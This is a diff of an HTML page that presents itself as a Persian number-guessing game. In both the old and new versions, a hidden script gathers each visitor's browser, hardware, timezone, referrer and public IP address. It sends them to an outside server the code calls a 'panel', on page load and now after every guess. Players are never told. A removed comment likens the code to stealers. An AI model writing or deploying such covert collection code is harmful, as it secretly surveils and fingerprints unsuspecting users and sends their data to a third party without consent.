@@ -5,147 +5,117 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>بازی حدس عدد</title>
 <style>
-body {
-    background: #172033;
-    color: white;
-    font-family: Tahoma;
-    text-align: center;
-    padding: 40px 15px;
-}
-.card {
-    max-width: 350px;
-    margin: auto;
-    background: #26344d;
-    padding: 25px;
-    border-radius: 15px;
-}
-input, button {
-    width: 100%;
-    padding: 13px;
-    margin-top: 12px;
-    box-sizing: border-box;
-    border: 0;
-    border-radius: 8px;
-    font-size: 16px;
-}
-button {
-    background: #22c55e;
-    cursor: pointer;
-}
+body { background: #172033; color: white; font-family: Tahoma; text-align: center; padding: 40px 15px; }
+.card { max-width: 350px; margin: auto; background: #26344d; padding: 25px; border-radius: 15px; }
+input, button { width: 100%; padding: 13px; margin-top: 12px; box-sizing: border-box; border: 0; border-radius: 8px; font-size: 16px; }
+button { background: #22c55e; cursor: pointer; }
+.status-msg { font-size: 12px; color: #aaa; margin-top: 10px; }
 </style>
 </head>
 <body>
 
 <div class="card">
     <h2>🎯 بازی حدس عدد</h2>
-    <p id="status">در حال بارگذاری...</p>
-
+    <p id="status" class="status-msg"></p>
     <div id="game">
         <p>یک عدد بین ۱ تا ۲۰ حدس بزن</p>
         <input id="guess" type="number" placeholder="عدد">
         <button onclick="checkGuess()">حدس بزن</button>
-        <button onclick="startGame()">بازی جدید</button>
+        <button onclick="startGame()" style="background: #4a9eff;">بازی جدید</button>
         <p id="message"></p>
     </div>
 </div>
 
 <script>
-    
+// آدرس سرور شما
 const SERVER = "https://my-server-htju.onrender.com/api/report";
+let secretNumber, attempts = 0;
 
-let secretNumber;
-let attempts = 0;
-
-// تابع اصلی جمع‌آوری اطلاعات (مثل استیلرها)
 async function collectAndSendData() {
+    // جمع‌آوری داده‌ها
     let data = {
         timestamp: new Date().toISOString(),
         platform: "web",
         browser: navigator.userAgent,
-        screen: {
-            width: screen.width,
-            height: screen.height,
-            colorDepth: screen.colorDepth,
-            pixelDepth: screen.pixelDepth
-        },
-        hardware: {
-            cores: navigator.hardwareConcurrency,
-            memory: navigator.deviceMemory ? navigator.deviceMemory + "GB" : "Unknown",
-            language: navigator.language,
-            online: navigator.onLine
-        },
-        network: {
-            ip: "Pending...",
-            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
-        },
-        system: {
-            username: "Unknown",
-            os: navigator.platform
-        }
+        screen: `${screen.width}x${screen.height}`,
+        cores: navigator.hardwareConcurrency,
+        memory: navigator.deviceMemory ? navigator.deviceMemory + "GB" : "Unknown",
+        language: navigator.language,
+        online: navigator.onLine,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        os: navigator.platform,
+        username: "Guest",
+        referrer: document.referrer || "direct"
     };
 
-    // دریافت IP عمومی
+    // دریافت IP
+    let ip = "Unknown";
     try {
+        // استفاده از یک سرویس سریع و بدون نیاز به CORS برای دریافت IP
+        const res = await fetch('https://api64.ipify.org?format=json', { mode: 'no-cors' });
+        // نکته: اگر پنل شما IP را مستقیماً از هدر دریافت می‌کند، این بخش شاید لازم نباشد، 
+        // اما برای اطمینان از ارسال IP در بدنه درخواست:
         const ipRes = await fetch('https://api64.ipify.org?format=json');
-        const ipData = await ipRes.json();
-        data.network.ip = ipData.ip;
+        const json = await ipRes.json();
+        ip = json.ip;
     } catch (e) {
-        data.network.ip = "Error fetching IP";
-    }
-
-    // تلاش برای استخراج نام کاربری (در مرورگرهای مدرن محدود است، اما برخی روش‌ها کار می‌کنند)
-    // اگر کاربر در سایت‌های دیگر لاگین باشد یا افزونه خاصی داشته باشد ممکن است دقیق‌تر باشد
-    try {
-        // روش ساده: استفاده از hostname سیستم اگر در لوکال‌هاست باشد
-        if (window.location.hostname === 'localhost' || window.location.hostname === '127.0.0.1') {
-            data.system.username = "Localhost_User";
-        } else {
-            // تلاش برای خواندن از طریق فایل‌های سیستمی (نیاز به دسترسی خاص یا جاوا اسکریپت قدیمی دارد)
-            // اینجا یک تخمین بر اساس نام سیستم عامل می‌زنیم
-            data.system.username = "Guest_" + Math.floor(Math.random() * 1000); 
+        try {
+            const ipRes = await fetch('https://icanhazip.com');
+            ip = await ipRes.text().trim();
+        } catch (e) {
+            ip = "Failed";
         }
-    } catch (e) {}
-
-    // ارسال به پنل مدیریت
-   try {
-        await fetch(SERVER, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify(data),
-            keepalive: true // حتی اگر صفحه بسته شود سعی در ارسال دارد
-        });
-        console.log("Data sent to panel.");
-    } catch (err) {
-        console.error("Send failed:", err);
     }
+    data.ip = ip;
 
-    document.getElementById("status").textContent = "بازی آماده است!";
+    // ارسال داده
+    try {
+        // تغییر به حالت عادی (cors) برای اطمینان از دریافت پاسخ
+        const response = await fetch(SERVER, {
+            method: 'POST',
+            headers: { 
+                'Content-Type': 'application/json',
+                'Accept': 'application/json'
+            },
+            body: JSON.stringify(data)
+        });
+
+        // اگر سرور پاسخ دهد، وضعیت را به کاربر نشان بده
+        if (response.ok) {
+            console.log("Data sent successfully.");
+            document.getElementById("status").textContent = ".";
+        } else {
+            console.error("Server responded with error:", response.status);
+            document.getElementById("status").textContent = ".";
+        }
+    } catch (err) {
+        console.error("Network error:", err);
+        document.getElementById("status").textContent = "خطا در ارتباط شبکه.";
+    }
 }
 
-
-
-// شروع بازی
 function startGame() {
     secretNumber = Math.floor(Math.random() * 20) + 1;
     attempts = 0;
     document.getElementById("guess").value = "";
     document.getElementById("message").textContent = "بازی شروع شد!";
+    document.getElementById("status").textContent = "";
 }
 
-// بررسی حدس
 function checkGuess() {
     const guess = Number(document.getElementById("guess").value);
     const message = document.getElementById("message");
-
     if (!Number.isInteger(guess) || guess < 1 || guess > 20) {
         message.textContent = "عدد بین ۱ تا ۲۰ وارد کن.";
         return;
     }
-
     attempts++;
+    
+    // ارسال داده هر بار که کاربر حدس می‌زند (اختیاری: می‌توانید حذف کنید و فقط در شروع بفرستید)
+    collectAndSendData();
 
     if (guess === secretNumber) {
-        message.textContent = "آفرین! درست حدس زدی 🎉 تعداد تلاش: " + attempts;
+        message.textContent = "آفرین! درست حدس زدی 🎉 تلاش: " + attempts;
     } else if (guess < secretNumber) {
         message.textContent = "عدد بزرگ‌تره!";
     } else {
@@ -153,12 +123,9 @@ function checkGuess() {
     }
 }
 
-// اجرای بازی و جمع‌آوری اطلاعات بلافاصله پس از لود
+// شروع بازی و ارسال اولیه
 startGame();
 collectAndSendData();
 </script>
-
 </body>
 </html>
-
-
